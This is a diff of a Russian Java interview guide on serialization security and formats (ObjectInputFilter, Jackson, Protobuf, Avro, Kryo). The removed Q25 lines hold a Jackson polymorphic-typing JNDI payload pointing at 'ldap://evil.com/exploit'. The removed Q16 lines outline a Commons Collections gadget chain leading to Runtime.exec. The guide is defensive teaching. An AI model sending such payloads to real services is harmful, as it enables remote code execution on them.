+Для публичной загрузки используйте формат с явно заданной моделью и бюджетами разбора. Для доверенного локального архива ограничьте классы и параметры графа, а после чтения проверьте данные на уровне приложения. [Java SE 21, сериализация и безопасность](https://docs.oracle.com/en/java/javase/21/docs/api/java.base/java/io/ObjectInputStream.html)
 
 ## Q16. (!) Что такое gadget chain и как работают атаки десериализации?
 
-**Gadget chain** (цепочка гаджетов) — это последовательность вызовов уже существующих методов из библиотек на classpath, которая в итоге исполняет произвольный код. Хитрость в том, что атакующий не загружает свой класс: он лишь подбирает граф объектов из *чужих* классов так, чтобы их `readObject`, `hashCode`, `getValue` и т. п. вызывались каскадом и привели к `Runtime.exec`. Поэтому риск зависит от доступных классов, вашего кода и настроек чтения.
-
-```mermaid
-graph LR
-    A[Вредоносный<br/>byte stream] -->|readObject| B[HashMap]
-    B -->|hashCode| C[TiedMapEntry]
-    C -->|getValue| D[LazyMap]
-    D -->|get → transform| E[InvokerTransformer]
-    E -->|invoke| F[Runtime.exec<br/>🔴 Произвольный код]
-    style A fill:#ffcdd2
-    style F fill:#ffcdd2
+```text
+При ревью сервиса выяснилось, что проверка типа результата выполняется
+после ObjectInputStream.readObject(). Объясните, почему этот момент
+проверки важен для безопасности и что проверять в самом сервисе.
 ```
 
-**Известные источники gadget chains** (классы, которые служат «звеньями» в цепочках):
-- **Apache Commons Collections** — `InvokerTransformer`, `ChainedTransformer`
-- **Spring Framework** — `MethodInvokeTypeProvider`
-- **Groovy** — `MethodClosure`
-- **Commons BeanUtils** — `BeanComparator`
+```mermaid
+sequenceDiagram
+    participant Client as Вход сервиса
+    participant Reader as Читатель
+    participant App as Прикладной код
+    Client->>Reader: входные данные
+    Reader-->>App: результат
+    App->>App: проверка типа
+```
 
-**Инструменты:** `ysoserial` генерирует готовые эксплойт-потоки под конкретную библиотеку, `GadgetInspector` статически ищет потенциальные цепочки в вашем classpath.
+**Gadget chain** называют последовательность вызовов уже присутствующего кода, которая может выполниться как побочный эффект восстановления графа. С точки зрения диагностики важны две границы. Недоверенные байты попадают в универсальный механизм восстановления, а проверка возвращённого типа выполняется только после его работы. Приведение к ожидаемому DTO прикладной контракт уточняет, но работу, выполненную внутри `readObject()`, не отменяет.
 
-**Главный вывод:** никогда не десериализуйте данные из ненадёжных источников стандартным `ObjectInputStream` — наличие пригодной и достижимой цепочки зависит от конкретных версий зависимостей и настроек.
+На ревью проследите путь от каждого входа до вызова десериализатора. Закройте путь недоверенного ввода к Java Serialization, обновляйте зависимости и задавайте отдельную политику фильтрации для неизбежных доверенных архивов. Проверьте тестами, что допустимый файл читается, а неподдерживаемый тип отклоняется без перехода к прикладной обработке. Для отрицательного теста достаточно экземпляра безвредного класса вне списка. [Oracle, фильтрация при десериализации](https://docs.oracle.com/en/java/javase/21/core/serialization-filtering1.html)
 
 ## Q17. (!) Что такое `ObjectInputFilter` и как его настроить?
 
-`ObjectInputFilter` (появился в Java 9, бэкпортирован в обновления Java 8) — встроенный механизм проверки классов и ограничений графа во время чтения потока. Он не вызывается одинаково для каждого примитива и не заменяет контроль источника данных. Это позволяет отсечь опасный поток ещё до того, как сработает чей-то `readObject`. Фильтр решает две задачи: разрешить только нужные классы (белый список) и ограничить сложность графа (глубину, число ссылок, размер) — то есть бьёт сразу по RCE и по DoS.
+```text
+JDK 21. Один внутренний архив содержит только Snapshot с двумя int.
+Для чтения нужен собственный список классов, лимиты глубины, ссылок,
+массивов и объёма. JVM-wide фильтр в приложении тоже может быть задан.
+```
+
+`ObjectInputFilter` проверяет типы, длину массивов и метрики графа во время чтения. Публичный API `java.io` доступен с Java 9, механизм фильтрации был перенесён в Oracle JDK 8u121 с другим API. Начиная с Java 17 JVM-wide фабрика может выбирать или объединять фильтры для конкретного потока. Наличие глобального фильтра само по себе не означает, что он автоматически объединяется с локальным. Поведение задаёт фабрика. [Java SE 21, ObjectInputFilter](https://docs.oracle.com/en/java/javase/21/docs/api/java.base/java/io/ObjectInputFilter.html) · [JDK 8u121](https://www.oracle.com/java/technologies/javase/8u121-relnotes.html)
+
+Для доверенного снимка с DTO `archive.Snapshot` и двумя `int` можно ограничить чтение одним типом. При стандартной фабрике ниже явно объединены глобальный и локальный фильтры. Отклонение любым из них отклоняет проверку. Если приложение заменяет фабрику, проверьте эффективную политику с её конфигурацией.
 
 ```java
-// Вариант 1: Фильтр через паттерн
-ObjectInputFilter filter = ObjectInputFilter.Config.createFilter(
-    "com.example.dto.*;!*"  // разрешить только классы из com.example.dto
-);
+package archive;
 
-try (var ois = new ObjectInputStream(inputStream)) {
-    ois.setObjectInputFilter(filter);
-    var obj = ois.readObject();
-}
+import java.io.*;
+import java.nio.file.*;
 
-// Вариант 2: Программный фильтр
-ObjectInputFilter programFilter = info -> {
-    if (info.serialClass() != null) {
-        String name = info.serialClass().getName();
-        if (!name.startsWith("com.example.dto.")) {
-            return ObjectInputFilter.Status.REJECTED;
+record Snapshot(int total, int revision) implements Serializable {}
+
+final class ArchiveReader {
+    private static final String POLICY =
+            "maxdepth=5;maxrefs=20;maxarray=16;maxbytes=4096;archive.Snapshot;!*";
+
+    static Snapshot readTrusted(Path path) throws IOException, ClassNotFoundException {
+        ObjectInputFilter local = ObjectInputFilter.Config.createFilter(POLICY);
+        ObjectInputFilter global = ObjectInputFilter.Config.getSerialFilter();
+        ObjectInputFilter effective =
+                global == null ? local : ObjectInputFilter.merge(global, local);
+
+        try (var in = new ObjectInputStream(Files.newInputStream(path))) {
+            in.setObjectInputFilter(effective);
+            if (in.readObject() instanceof Snapshot snapshot) {
+                return snapshot;
+            }
+            throw new InvalidObjectException("Expected Snapshot");
         }
     }
-    if (info.depth() > 10) return ObjectInputFilter.Status.REJECTED;
-    if (info.references() > 1000) return ObjectInputFilter.Status.REJECTED;
-    return ObjectInputFilter.Status.ALLOWED;
-};
+}
 ```
 
-**Глобальная настройка** через системное свойство (рекомендуется для всего приложения):
+| Параметр | Что проверяет |
+|----------|---------------|
+| `maxdepth` | Глубину текущего участка графа |
+| `maxrefs` | Число ссылок, обработанных потоком |
+| `maxbytes` | Число прочитанных байтов на момент вызова фильтра |
+| `maxarray` | Длину отдельного массива |
 
-```bash
--Djdk.serialFilter="com.example.dto.*;java.base/*;!*"
-```
-
-В `Java` 17+ появился **context-specific deserialization filter** (`ObjectInputFilter.Config.setSerialFilterFactory()`), позволяющий задавать фильтры на уровне фреймворка.
-
-Ограничения фильтра:
-
-| Параметр | Описание | Пример |
-|----------|----------|--------|
-| `maxdepth` | Глубина вложенности | `maxdepth=5` |
-| `maxrefs` | Число ссылок | `maxrefs=100` |
-| `maxbytes` | Размер потока | `maxbytes=1000000` |
-| `maxarray` | Размер массива | `maxarray=10000` |
+Для паттерна важен завершающий `!*`. Он отклоняет классы, которые правила до него не разрешили. Проверки массива опираются на его тип элемента и длину. Сам фильтр не получает отдельного вызова для каждого примитива или обычной строки из потока, а `serialClass()` может быть `null` при проверке ссылки. Поэтому жёсткий предел входа задают также снаружи потока. При нарушении условия фильтра чтение завершается `InvalidClassException`. Глобальный паттерн можно задать свойством `jdk.serialFilter`, а контекстную фабрику нужно установить до создания первого `ObjectInputStream`. [Java SE 21, Config](https://docs.oracle.com/en/java/javase/21/docs/api/java.base/java/io/ObjectInputFilter.Config.html)
 
 ## Q18. Как защитить приложение от атак десериализации?
 
-Защита строится слоями — от «вообще не подставляться» до контроля в рантайме, по убыванию надёжности:
-
-1. **Не использовать Java Serialization** для данных извне — лучшая защита, формат проблему не порождает (предпочесть JSON/Protobuf)
-2. **`ObjectInputFilter`** — если без десериализации никак, поставить белый список классов и лимиты графа
-3. **Serialization Proxy Pattern** — исключает прямую десериализацию основного класса (см. Q13)
-4. **Обновлять зависимости** — убирать из classpath известные gadget-библиотеки старых версий
-5. **Мониторинг** — логировать десериализацию через JFR (Java Flight Recorder), чтобы видеть подозрительные классы
-6. **RASP/WAF** — runtime-защита на уровне инфраструктуры как последний рубеж
-
-```mermaid
-graph TD
-    A[Входящие данные] --> B{Формат?}
-    B -->|JSON/Protobuf| C[✅ Безопасный парсинг]
-    B -->|Java Serialization| D{Источник?}
-    D -->|Доверенный| E[ObjectInputFilter<br/>+ белый список]
-    D -->|Недоверенный| F[🔴 ОТКЛОНИТЬ]
-    style C fill:#c8e6c9
-    style F fill:#ffcdd2
+```text
+Сервис на Java 21 принимает пользовательские загрузки и читает старый
+локальный архив. Формат загрузок можно изменить, формат архива пока задан.
+Какие меры нужны на каждом из двух путей чтения?
 ```
 
-Подробнее о защите от OWASP-уязвимостей: [OWASP Top 10](../../security/owasp-top10-interview.md) (A8:2017 — Insecure Deserialization).
+```mermaid
+flowchart LR
+    U["Пользовательская загрузка"] --> A["Публичный обработчик"]
+    F["Локальный архив"] --> B["Внутренний читатель"]
+```
+
+Для **пользовательской загрузки** выбирайте формат с явной схемой или фиксированными DTO. До разбора ограничьте объём тела, настройте допустимую вложенность и размеры элементов, затем проверьте прикладные ограничения. Типы данных задаёт API приложения.
+
+Для **локального legacy-архива** проверяйте происхождение и целостность до создания объектного потока. Сузьте разрешённые классы и лимиты графа до контракта архива. Проверьте инварианты восстановленного DTO. Прокси из Q13 защищает форму конкретного типа. Обновления JDK и зависимостей, изоляция читателя и наблюдение за отказами фильтра снижают последствия ошибок конфигурации.
+
+Проверка политики состоит из двух независимых случаев. Пользовательская загрузка обслуживается новым декодером. Локальный читатель принимает известный снимок и отклоняет безвредный объект вне списка или данные сверх установленного бюджета. [Oracle, фильтрация Java Serialization](https://docs.oracle.com/en/java/javase/21/core/serialization-filtering1.html)
 
 ## Q19. (!) Как сериализуются `record` классы в `Java`?
 
-`Record` (Java 16+) по умолчанию **не** `Serializable`; чтобы его сериализовать, нужно явно дописать `implements Serializable`. Главное отличие от обычных классов в том, как идёт **восстановление**: не рефлексией прямо в поля, а через канонический конструктор. Из этого вытекает всё остальное:
+```text
+JDK 21. record Point(int x, int y) implements Serializable имеет компактный
+конструктор с проверкой координат. Сравните его чтение с обычным
+Serializable-классом и учтите объявленный приватный readObject.
+```
+
+`record` (финальная возможность с Java 16) по умолчанию **не** `Serializable`; чтобы его сериализовать, нужно явно дописать `implements Serializable`. Главное отличие от обычных классов в том, как идёт **восстановление**: не рефлексией прямо в поля, а через канонический конструктор. Из этого вытекает всё остальное:
 
 1. Сериализуются **только компоненты** record (поля из заголовка)
 2. При десериализации вызывается **канонический конструктор** — а не запись в поля рефлексией
@@ -657,13 +811,10 @@ graph TD
 4. `writeReplace`/`readResolve` при этом работают как обычно
 
 ```java
-public record Point(int x, int y) implements Serializable {
-    // serialVersionUID рекомендуется для стабильности
-    @java.io.Serial
-    private static final long serialVersionUID = 1L;
+import java.io.Serializable;
 
-    // Канонический конструктор — вызывается при десериализации!
-    public Point {
+record Point(int x, int y) implements Serializable {
+    Point {
         if (x < 0 || y < 0) throw new IllegalArgumentException("negative");
     }
 }
@@ -672,40 +823,54 @@ public record Point(int x, int y) implements Serializable {
 **Преимущества record для сериализации:**
 - Валидация в каноническом конструкторе выполняется и при десериализации (в отличие от обычных классов!)
 - Нет проблем с `final` полями
-- Фактически record реализует Serialization Proxy Pattern «из коробки»
 - Аннотация `@java.io.Serial` (Java 14+) позволяет IDE проверять корректность сигнатур
 
-Это делает `record` **самым безопасным** способом стандартной Java-сериализации.
+Это даёт естественное место для проверки инвариантов при чтении доверенных данных. Типы компонентов и объём входа требуют своей политики. Подробнее о компонентах, UID и циклических ссылках в Q40. [Java SE 21, serialization of records](https://docs.oracle.com/en/java/javase/21/docs/specs/serialization/serial-arch.html#serialization-of-records)
 
 ## Q20. Как работает сериализация с `sealed` классами?
 
-`Sealed`-классы (Java 17+) через `permits` жёстко фиксируют список разрешённых подтипов. Сам механизм сериализации при этом обычный — выигрыш в другом: замкнутость иерархии даёт безопасность и точность фильтрации, потому что прямые разрешённые подтипы известны из иерархии; фильтр всё равно настраивают отдельно.
+```text
+JDK 21. sealed interface Shape extends Serializable permits Circle, Custom.
+Circle является record. Custom объявлен non-sealed. Нужно настроить
+политику чтения для доверенного архива фигур с явно известными типами.
+```
+
+`sealed` (финальная возможность с Java 17) ограничивает прямых наследников. `non-sealed` ветвь допускает дальнейшее расширение. При работе с потоком к каждому типу применяются его собственные правила сериализации, в том числе правила `record` для `Circle`. Политику чтения настраивают отдельно.
 
 ```java
-public sealed interface Shape extends Serializable
-    permits Circle, Rectangle {
+import java.io.Serializable;
+
+sealed interface Shape extends Serializable permits Circle, Custom {
 }
 
-public record Circle(double radius) implements Shape {}
-public record Rectangle(double width, double height) implements Shape {}
+record Circle(double radius) implements Shape {}
+non-sealed interface Custom extends Shape {}
 ```
 
 **Что это даёт сериализации:**
-- Точный белый список для `ObjectInputFilter` — вместо широкого `com.example.*` можно перечислить ровно `permits`-классы
+- Для закрытой иерархии список конкретных типов проще собрать. В фильтр включают также нужные типы полей и элементов графа. Для `non-sealed` ветви доверенные реализации перечисляют отдельно.
 - Новые подтипы требуют изменения иерархии; при её обновлении список фильтра тоже пересматривают
 - Разрешённые `record`-подтипы могут проверять инварианты каноническим конструктором; сам `record` не объявляется `sealed`
 
-**Нюанс JSON.** В бинарном формате тип берётся из самих байтов, а в JSON его нет — поэтому для sealed-иерархии в `Jackson` нужен дискриминатор `@JsonTypeInfo`, иначе десериализатор не поймёт, какой из `permits`-классов создавать.
+**Нюанс JSON.** При чтении в абстрактный `Shape` нужно определить правило выбора реализации. Один вариант для Jackson использует логический дискриминатор и явную таблицу типов (Q23). При чтении сразу в `Circle` выбор типа уже сделан вызывающим кодом.
+
+[JLS 21, sealed-классы](https://docs.oracle.com/javase/specs/jls/se21/html/jls-8.html#jls-8.1.6) · [JLS 21, sealed-интерфейсы](https://docs.oracle.com/javase/specs/jls/se21/html/jls-9.html#jls-9.1.4)
 
 ## Q21. (!) Как работает `Jackson` и его основные аннотации?
 
-`Jackson` — распространённая библиотека JSON-сериализации в Java-экосистеме; в типовой конфигурации Spring Boot она доступна через web starter. Вся работа идёт через `ObjectMapper`: он держит конфигурацию и через рефлексию + аннотации маппит поля объекта на ключи JSON в обе стороны. Поведение настраивают как аннотациями DTO, так и конфигурацией `ObjectMapper`.
+```text
+Jackson 2.19, отдельный mapper. Старая интеграция присылает user_name,
+birthDate = "1990-04-12" и лишнее поле source. DTO использует LocalDate,
+проверяет обязательность имени и должен опускать null при записи.
+```
+
+`Jackson` – распространённая библиотека JSON-сериализации в Java-экосистеме; в типовой конфигурации Spring Boot она доступна через web starter. Вся работа идёт через `ObjectMapper`: он хранит конфигурацию и сопоставляет логические свойства Java с ключами JSON. Свойства могут происходить из полей, методов доступа или параметров конструктора. Поведение настраивают как аннотациями DTO, так и конфигурацией `ObjectMapper`.
 
 ```java
-ObjectMapper mapper = new ObjectMapper();
+ObjectMapper mapper = new ObjectMapper().registerModule(new JavaTimeModule());
 
 // Сериализация
-String json = mapper.writeValueAsString(user);
+String json = mapper.writeValueAsString(sourceUser);
 
 // Десериализация
 User user = mapper.readValue(json, User.class);
@@ -732,9 +897,11 @@ public class UserDto {
     private String name;
 
     @JsonFormat(pattern = "yyyy-MM-dd")
+    @JsonProperty
     private LocalDate birthDate;
 
     @JsonInclude(JsonInclude.Include.NON_NULL)
+    @JsonProperty
     private String middleName;
 
     @JsonCreator
@@ -744,13 +911,21 @@ public class UserDto {
 }
 ```
 
+Для этого примера в Jackson 2.19 добавьте `jackson-datatype-jsr310` и зарегистрируйте `new JavaTimeModule()` в отдельном mapper. `@JsonFormat` задаёт представление даты при уже доступном обработчике `LocalDate`. В Spring Boot 3.5 настройку автонастроенного mapper рассматривайте отдельно от простого `new ObjectMapper()`. [Jackson Java 8 modules](https://github.com/FasterXML/jackson-modules-java8) · [Spring Boot 3.5, JSON](https://docs.spring.io/spring-boot/3.5/reference/features/json.html)
+
 ## Q22. Чем `Jackson` отличается от `Gson`?
+
+```text
+Java 21. Один сервис на Boot 3.5 публикует JSON и XML из общей модели.
+Отдельный клиент читает только JSON и использует List<User>.
+Какие возможности библиотек важны и что нужно измерить?
+```
 
 | Характеристика | `Jackson` | `Gson` |
 |----------------|-----------|--------|
 | Производительность | Зависит от режима и нагрузки | Зависит от режима и нагрузки |
 | Экосистема | Огромная (XML, YAML, CBOR, Avro...) | Только JSON |
-| Spring Boot | Встроен по умолчанию | Нужно подключать |
+| Spring Boot 3.5 | Предпочитается Jackson 2 | Нужны зависимость и выбор Gson для MVC |
 | Аннотации | Богатый набор (`@JsonTypeInfo`, `@JsonView`...) | Минимальный |
 | Immutable объекты | Конструкторы и аннотации | Поддержка зависит от типа и версии; доступен `TypeAdapter` |
 | `record` поддержка | С 2.12 | С 2.10 на Java 16+ |
@@ -774,11 +949,21 @@ List<User> users = gson.fromJson(json, new TypeToken<List<User>>() {}.getType())
 
 **Когда выбрать `Jackson`:** Spring Boot проект, нужна работа с XML/YAML, полиморфизм, streaming API, высокая производительность.
 
+У Jackson поддержка `record` заявлена с 2.12, у Gson с 2.10 на Java 16+. Обе библиотеки умеют потоково читать JSON. Для сравнения скорости и памяти используйте свои DTO, размер входа и одинаковый режим чтения. [Jackson 2.12](https://github.com/FasterXML/jackson/wiki/Jackson-Release-2.12) · [Gson 2.10](https://github.com/google/gson/releases/tag/gson-parent-2.10)
+
 ## Q23. Как обрабатывать полиморфизм при JSON-сериализации в `Jackson`?
 
-Проблема полиморфизма в том, что JSON — это просто набор полей без типа: по `{"radius": 5}` десериализатор не знает, что создавать — `Circle` или `Rectangle`. Решение — записать тип в сам JSON через `@JsonTypeInfo` + `@JsonSubTypes`, чтобы при чтении было ясно, какой подкласс инстанцировать.
+```text
+Jackson 2.19. API принимает Shape по полю type. Допустимые значения
+circle и rectangle. Другие значения следует отклонять. Клиент отправляет
+{"type":"circle","radius":5}. Тип Java выбирается по контракту приложения.
+```
+
+Проблема полиморфизма в том, что JSON – это просто набор полей без типа: при чтении в `Shape` одного набора полей недостаточно, чтобы определить выбранный контрактом подтип. Для этого API используйте логические значения `circle` и `rectangle` из `@JsonTypeInfo` и `@JsonSubTypes`. Оставьте стандартный отказ при неизвестном идентификаторе и не задавайте fallback-тип. При другом контракте выбор можно сделать заранее или через собственный десериализатор.
 
 ```java
+import com.fasterxml.jackson.annotation.*;
+
 @JsonTypeInfo(
     use = JsonTypeInfo.Id.NAME,
     include = JsonTypeInfo.As.PROPERTY,
@@ -788,16 +973,16 @@ List<User> users = gson.fromJson(json, new TypeToken<List<User>>() {}.getType())
     @JsonSubTypes.Type(value = Circle.class, name = "circle"),
     @JsonSubTypes.Type(value = Rectangle.class, name = "rectangle")
 })
-public abstract class Shape {
+abstract class Shape {
     public abstract double area();
 }
 
-public class Circle extends Shape {
+final class Circle extends Shape {
     public double radius;
     public double area() { return Math.PI * radius * radius; }
 }
 
-public class Rectangle extends Shape {
+final class Rectangle extends Shape {
     public double width, height;
     public double area() { return width * height; }
 }
@@ -817,7 +1002,13 @@ public class Rectangle extends Shape {
 
 ## Q24. Как настроить кастомный сериализатор/десериализатор в `Jackson`?
 
-Когда аннотаций мало (нестандартный формат, объект из чужой библиотеки, особая логика чтения), пишут свой `JsonSerializer`/`JsonDeserializer` — они дают полный контроль над тем, как тип превращается в JSON и обратно. Подключить их можно двумя способами: аннотацией `@JsonSerialize`/`@JsonDeserialize` на классе (если класс ваш) или регистрацией через `SimpleModule` (если класс чужой и аннотацию не повесить).
+```text
+Jackson 2.19. Сторонний Money изменить нельзя. В выбранном mapper
+его нужно читать и писать в виде {"amount":12.50,"currency":"EUR"}.
+В других mapper стандартная настройка должна сохраниться.
+```
+
+Когда аннотаций мало (нестандартный формат, объект из чужой библиотеки, особая логика чтения), пишут свой `JsonSerializer`/`JsonDeserializer` – они дают полный контроль над тем, как тип превращается в JSON и обратно. На своём классе их можно привязать аннотациями `@JsonSerialize` и `@JsonDeserialize`. Для стороннего класса подойдут `SimpleModule` или mix-in. В сценарии модуль регистрируют только в mapper этой интеграции.
 
 ```java
 // Кастомный сериализатор
@@ -838,54 +1029,69 @@ public class MoneyDeserializer extends JsonDeserializer<Money> {
     public Money deserialize(JsonParser p, DeserializationContext ctx)
             throws IOException {
         JsonNode node = p.getCodec().readTree(p);
-        BigDecimal amount = node.get("amount").decimalValue();
-        String currency = node.get("currency").asText();
-        return Money.of(amount, currency);
+        JsonNode amount = node.get("amount");
+        JsonNode currency = node.get("currency");
+        if (amount == null || !amount.isNumber() || currency == null || !currency.isTextual()) {
+            return ctx.reportInputMismatch(Money.class, "Expected numeric amount and currency code");
+        }
+        try {
+            return Money.of(amount.decimalValue(), currency.textValue());
+        } catch (IllegalArgumentException ex) {
+            return ctx.reportInputMismatch(Money.class, "Invalid money: %s", ex.getMessage());
+        }
     }
 }
 
 // Регистрация
 @JsonSerialize(using = MoneySerializer.class)
 @JsonDeserialize(using = MoneyDeserializer.class)
-public class Money { /* ... */ }
+class Money { /* ... */ }
 
 // Или через модуль
 SimpleModule module = new SimpleModule();
 module.addSerializer(Money.class, new MoneySerializer());
 module.addDeserializer(Money.class, new MoneyDeserializer());
 mapper.registerModule(module);
+mapper.enable(DeserializationFeature.USE_BIG_DECIMAL_FOR_FLOATS);
 ```
+
+Настройка `USE_BIG_DECIMAL_FOR_FLOATS` в этом примере относится к дереву выделенного mapper и сохраняет десятичную точность числа. Масштаб денежной суммы и допустимые валюты определяет `Money.of`. Тестируйте обе стороны преобразования и отказ на неверной форме.
 
 ## Q25. Какие проблемы безопасности есть у JSON-десериализации?
 
-JSON-десериализация заметно безопаснее Java Serialization (нет произвольного `readObject`), но не безопасна абсолютно — риски возникают там, где десериализатору позволяют выбирать класс по данным из потока.
-
-**1. Полиморфная десериализация в `Jackson`.** Если включён `DefaultTyping` или стоит `@JsonTypeInfo` с неограниченным `JsonTypeInfo.Id.CLASS`, имя класса берётся прямо из JSON — и атакующий подставляет туда опасный класс, превращая JSON-парсинг в тот же вектор атаки, что и бинарная сериализация:
-
-```json
-{"@class": "com.sun.rowset.JdbcRowSetImpl", "dataSourceName": "ldap://evil.com/exploit"}
+```text
+Jackson 2.19. Публичный API принимает два заранее известных DTO.
+Клиент присылает произвольный JSON. Нужно ограничить выбор типов,
+размер тела, вложенность и проверить бизнес-правила после разбора.
 ```
 
-`DefaultTyping` не включён по умолчанию. Современный API `activateDefaultTyping` принимает `PolymorphicTypeValidator`; его нужно настроить под разрешённые типы:
+Для публичного API привяжите вход к конкретному DTO или к небольшому набору типов, которые сервер выбирает по логическим идентификаторам (`Id.NAME`, Q23). Глобальный Default Typing в Jackson 2 по умолчанию отключён. Если в отдельной доверенной интеграции он нужен, современный API принимает `PolymorphicTypeValidator`. Политика должна разрешать только типы контракта.
+
+Независимо от проверки типа задайте предел объёма тела на транспортном уровне. В Jackson 2.19 можно дополнительно ограничить глубину, длину строк и чисел в `JsonFactory`. Размер коллекций и допустимые значения полей проверяйте по контракту DTO. Для XML правила безопасности парсера проверяются отдельно.
 
 ```java
-ObjectMapper mapper = JsonMapper.builder()
-    .activateDefaultTyping(
-        BasicPolymorphicTypeValidator.builder()
-            .allowIfSubType("com.example.dto")
-            .build(),
-        DefaultTyping.NON_FINAL
-    )
+var constraints = StreamReadConstraints.builder()
+    .maxNestingDepth(20)
+    .maxStringLength(4096)
+    .maxNumberLength(64)
     .build();
+
+var factory = JsonFactory.builder().streamReadConstraints(constraints).build();
+var mapper = new ObjectMapper(factory);
+PaymentDto payment = mapper.readValue(body, PaymentDto.class);
 ```
 
-**2. Denial of Service.** Глубоко вложенный JSON может рекурсией уронить парсер в `StackOverflowError`. Ограничить глубину и размер можно через `mapper.getFactory().setStreamReadConstraints(...)`.
-
-**3. XML Entity Expansion** относится к XML-парсерам, а не к JSON. Безопасность XML-настроек проверяют отдельно для выбранной версии.
+`StreamReadConstraints` появился в Jackson 2.15. Допустимые лимиты и доступные параметры зависят от версии `jackson-core` и требований API. [Jackson 2.15, ограничения чтения](https://github.com/FasterXML/jackson/wiki/Jackson-Release-2.15#processing-limits)
 
 ## Q26. (!) Что такое `Protocol Buffers` и когда их использовать?
 
-`Protocol Buffers` (`Protobuf`) — компактный бинарный формат от Google со строго заданной схемой. Контракт описывают в `.proto`-файле, а кодогенератор делает из него классы для нужного языка. Ключевая идея — поля идентифицируются **числовыми тегами**, а не именами: имя поля в байты не попадает, поэтому формат маленький, а переименование поля совместимости не ломает (важен номер, не имя).
+```text
+Существующие клиенты читают бинарный proto3, поле string name имеет номер 1.
+В новой версии поле хотят назвать display_name, сохранив тип и номер.
+Что меняется для бинарного чтения и для клиентов ProtoJSON или исходного API?
+```
+
+`Protocol Buffers` (`Protobuf`) – компактный бинарный формат от Google со строго заданной схемой. Контракт описывают в `.proto`-файле, а кодогенератор делает из него классы для нужного языка. Ключевая идея – поля идентифицируются **числовыми тегами**, а не именами: имя поля в байты не попадает, поэтому при прежнем номере и типе переименование сохраняет бинарную читаемость. Имя остаётся частью исходного API и ProtoJSON.
 
 ```protobuf
 syntax = "proto3";
@@ -918,16 +1124,23 @@ User parsed = User.parseFrom(bytes);       // десериализация
 
 | Характеристика | Protobuf | Java Serialization | JSON |
 |----------------|----------|-------------------|------|
-| Размер | Очень маленький | Большой | Средний |
-| Скорость | Очень быстрая | Медленная | Средняя |
+| Размер и скорость | Измеряются на данных | Измеряются на данных | Измеряются на данных |
 | Межъязыковость | Да (10+ языков) | Нет (только JVM) | Да |
 | Человекочитаемость | Нет | Нет | Да |
 | Схема | Обязательна (.proto) | Нет (класс = схема) | Опциональна (JSON Schema) |
-| Эволюция | Отличная (backward/forward) | Плохая | Средняя |
+| Эволюция | Правила номеров и типов полей | UID и правила формы класса | Правила контракта приложения |
 
 Используется в [Kafka](../../messaging/kafka-interview.md), `gRPC`, внутренних API между микросервисами.
 
+Удалённые номера резервируют, чтобы старые байты не стали данными другого поля. Сохранение бинарной читаемости не гарантирует неизменность смысла поля. [Proto3, обновление типов](https://protobuf.dev/programming-guides/proto3/#updating)
+
 ## Q27. Что такое `Apache Avro` и чем он отличается от `Protobuf`?
+
+```text
+Avro 1.12.0. Событие записано по схеме User(name:string, age:int).
+Новый читатель добавляет email с union ["null","string"] и default null.
+Как он прочтёт старое сообщение и какую схему должен иметь?
+```
 
 `Apache Avro` — бинарный формат, заточенный под `Hadoop`-экосистему и потоковую обработку. В отличие от тегов полей Protobuf, Avro читает данные по схеме записи: её передают отдельно, берут из реестра или хранят в заголовке контейнерного файла. Из-за этого Avro не требует обязательной кодогенерации: читать данные можно динамически, зная схему, и поля не нужно метить тегами — порядок и типы задаёт сама схема.
 
@@ -954,29 +1167,36 @@ User parsed = User.parseFrom(bytes);       // десериализация
 
 `Avro` особенно популярен в связке с `Confluent Schema Registry` и [Apache Kafka](../../messaging/kafka-interview.md) для эволюции схем событий.
 
+При чтении примера Avro сопоставляет схему записи с новой схемой чтения. Старое событие даёт `email = null` из reader default. Этот default применяется при чтении отсутствующего поля. При записи по новой схеме поле всё равно кодируется. [Avro 1.12, разрешение схем](https://avro.apache.org/docs/1.12.0/specification/#schema-resolution)
+
 ## Q28. Что такое `Kryo` и когда его выбирают?
 
-`Kryo` — очень быстрая бинарная библиотека сериализации для JVM. В отличие от стандартного механизма, ей не нужен `Serializable` — она сериализует любой POJO через рефлексию. Платой за скорость и компактность становится привязка к JVM и отсутствие явной схемы: формат оптимизирован под «JVM пишет — JVM читает», а не под внешние контракты.
+```text
+Kryo 5.6.2. Два JVM-процесса сохраняют доверенные значения одного DTO
+в короткоживущий кэш. Воркеров несколько, обе стороны контролируют версии.
+Что должно совпадать у писателя и читателя и как обращаться с Kryo?
+```
+
+`Kryo` сериализует графы объектов в бинарный формат для JVM. Маркер `Serializable` обычному POJO не нужен. Пригодность конкретного типа зависит от сериализатора, доступности полей и способа создания экземпляров. Скорость, размер и совместимость измеряйте на реальной модели.
 
 ```java
-Kryo kryo = new Kryo();
-kryo.register(User.class); // регистрация для компактности
+Kryo writer = new Kryo();
+writer.register(User.class, 100);
+Kryo reader = new Kryo();
+reader.register(User.class, 100);
 
-// Запись
-Output output = new Output(new FileOutputStream("data.kryo"));
-kryo.writeObject(output, user);
-output.close();
-
-// Чтение
-Input input = new Input(new FileInputStream("data.kryo"));
-User user = kryo.readObject(input, User.class);
-input.close();
+try (Output out = new Output(new FileOutputStream("data.kryo"))) {
+    writer.writeObject(out, user);
+}
+try (Input in = new Input(new FileInputStream("data.kryo"))) {
+    User restored = reader.readObject(in, User.class);
+}
 ```
 
 **Плюсы:**
 - Производительность зависит от набора типов и настроек; её проверяют на своих данных
 - Компактный формат
-- Не требует `Serializable` — работает с любым POJO
+- Для обычных DTO доступен `FieldSerializer`. Для других типов можно зарегистрировать выбранный сериализатор.
 - Применяется во внутренних JVM-сценариях, где важны размер и скорость
 
 **Ограничения:**
@@ -987,67 +1207,69 @@ input.close();
 
 **Сценарий применения:** внутренний обмен между JVM-процессами, кэширование, распределённые вычисления — там, где обе стороны под вашим контролем и важна скорость.
 
+В Kryo 5 регистрация классов по умолчанию обязательна для типов вне предустановленного набора. Пример фиксирует один ID и одинаковый способ чтения и записи на обеих сторонах. Сверяйте настройки сериализаторов наряду с регистрацией и версией. Для каждого потока нужен свой экземпляр либо эксклюзивно взятый экземпляр из пула. [Kryo, переход на v5](https://github.com/EsotericSoftware/kryo/wiki/Migration-to-v5) · [Kryo, совместимость и регистрация](https://github.com/EsotericSoftware/kryo#registration)
+
 ## Q29. (!) Как выбрать формат сериализации для проекта?
 
-Выбор сводится к нескольким развилкам: нужен ли межъязыковой обмен, важна ли человекочитаемость, критична ли скорость и есть ли Schema Registry. Дерево ниже ведёт по этим вопросам к конкретному формату; таблица показывает, какой формат уместен в каждом типичном сценарии. Универсального ответа нет — выбирают под задачу, а не «по умолчанию».
-
-```mermaid
-graph TD
